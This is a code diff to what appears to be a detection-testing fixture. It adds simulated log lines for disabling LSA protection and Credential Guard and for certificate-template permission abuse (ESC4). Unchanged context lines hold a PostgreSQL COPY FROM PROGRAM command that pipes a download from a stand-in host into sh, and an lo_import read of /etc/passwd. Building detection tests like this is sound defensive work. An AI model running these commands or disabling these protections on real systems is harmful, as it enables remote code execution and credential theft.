@@ -1886,4 +1886,13 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1531", desc: "Azure storage account keys regenerated, cutting off every existing client", line: "{\"eventTimestamp\": \"2026-09-20T09:20:00Z\", \"operationName\": {\"value\": \"Microsoft.Storage/storageAccounts/regenerateKey/action\", \"localizedValue\": \"Microsoft.Storage/storageAccounts/regenerateKey/action\"}, \"category\": {\"value\": \"Administrative\"}, \"status\": {\"value\": \"Succeeded\"}, \"resourceId\": \"/subscriptions/a/resourceGroups/rg/providers/Microsoft.Storage/storageAccounts/prodsa\", \"caller\": \"attacker@corp.com\", \"claims\": {\"ipaddr\": \"203.0.113.7\"}}" },
   { technique: "T1059.004", desc: "PostgreSQL COPY FROM PROGRAM running a shell command as the postgres account", line: "<86>Sep 20 09:20:09 pg01 postgres[4411]: LOG: statement: COPY cmd_out FROM PROGRAM 'curl -s http://203.0.113.9/p | sh' user=postgres db=prod" },
   { technique: "T1005", desc: "PostgreSQL lo_import reading a file off the database host", line: "<86>Sep 20 09:20:12 pg01 postgres[4414]: LOG: statement: SELECT lo_import('/etc/passwd') user=postgres db=prod" },
+
+  // Defensive controls switched off through the REGISTRY, which is how it is
+  // actually done — both rules read vulnerable drivers and product verdicts
+  // and not the one-line reg write — plus ESC4, which the ADCS rule's own
+  // name claims.
+  { technique: "T1562.001", desc: "LSA protection turned off via RunAsPPL before an LSASS dump", line: "<13>Sep 21 09:20:01 WS01 Sysmon: Registry value set: TargetObject: HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\RunAsPPL Details: DWORD (0x00000000) Image: C:\\Windows\\System32\\reg.exe User: CORP\\admin" },
+  { technique: "T1562.001", desc: "Credential Guard turned off via LsaCfgFlags", line: "<13>Sep 21 09:20:03 WS01 Sysmon: Registry value set: TargetObject: HKLM\\SYSTEM\\CurrentControlSet\\Control\\DeviceGuard\\LsaCfgFlags Details: DWORD (0x00000000) Image: C:\\Windows\\System32\\reg.exe User: CORP\\admin" },
+  { technique: "T1649", desc: "Certificate template security descriptor granting Write (ESC4)", line: "<13>Sep 21 09:20:05 CA01 Microsoft-Windows-Security-Auditing: EventID=4899 Certificate Services template was updated: Template=UserAuth Attribute: nTSecurityDescriptor granted Write to CORP\\jdoe" },
+  { technique: "T1649", desc: "Certificate template DACL modified, as a newer CA reports it", line: "<13>Sep 21 09:20:06 CA01 Microsoft-Windows-Security-Auditing: EventID=4900 Certificate Services template security was updated: Template=WebServer DACL modified by CORP\\jdoe" },
 ];
